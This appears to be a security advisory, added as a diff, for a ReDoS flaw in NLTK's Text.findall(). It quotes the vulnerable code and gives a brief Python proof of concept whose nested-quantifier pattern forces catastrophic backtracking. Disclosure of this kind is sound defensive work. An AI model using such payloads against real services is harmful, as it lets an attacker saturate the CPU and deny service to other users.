@@ -1,0 +1,50 @@
+NLTK: ReDoS in nltk.text.Text.findall() via unvalidated user-supplied regular expressions
+
+### Summary
+NLTK's `Text.findall()` and `TokenSearcher.findall()` methods accept user-supplied regular expressions and pass them to the Python `re` engine without timeout or validation, enabling catastrophic backtracking (ReDoS). This issue is isolated to the `nltk.text` module and was resolved in a prior commit.
+
+### Affected Code
+`nltk/text.py` — `TokenSearcher.findall()` (line 255) / `Text.findall()` (line 620)
+
+`TokenSearcher.__init__` builds an internal string by wrapping each token in angle brackets. The `findall()` method preprocesses the caller-supplied regexp and runs it directly against this string with no timeout:
+
+```python
+def findall(self, regexp):
+    # Preprocessing does NOT prevent catastrophic backtracking
+    regexp = re.sub(r"\s", "", regexp)
+    regexp = re.sub(r"<", "(?:<(?:", regexp)
+    regexp = re.sub(r">", ")>)", regexp)
+    regexp = re.sub(r"(?<!\\)\.", "[^>]", regexp)
+
+    # User-controlled regexp executed with no timeout
+    hits = re.findall(regexp, self._raw)
+```
+The preprocessing transforms `<` and `>` angle-bracket syntax but does not inspect or reject catastrophically backtracking patterns.
+
+### Proof of Concept
+```python
+import nltk
+import time
+
+# Token of 25 'a' characters produces self._raw = "<aaaaaaaaaaaaaaaaaaaaaaaa!>"
+# The trailing '!' ensures no match, forcing full backtracking.
+text = nltk.Text(["a" * 25 + "!"])
+
+# Pattern after transformation:
+#   <  →  (?:<(?:
+#   >  →  )>)
+# Becomes: (?:<(?:((a+)+)b)>)
+# re.findall runs this against "<aaaaaaaaaaaaaaaaaaaaaaaa!>" — hangs.
+
+start = time.time()
+text.findall(r"<((a+)+)b>")   # Never returns
+```
+
+### Impact
+Applications that expose `Text.findall()` to external input are vulnerable to a denial of service. An unauthenticated attacker can cause indefinite CPU saturation with one request, denying service to all other users of the Python process.
+
+### Remediation
+This vulnerability was patched in commit `d8e4753`. Users should update to the patched version.
+
+### Credit
+Tool: Kira by [Offgrid Security](https://www.offgridsec.com)
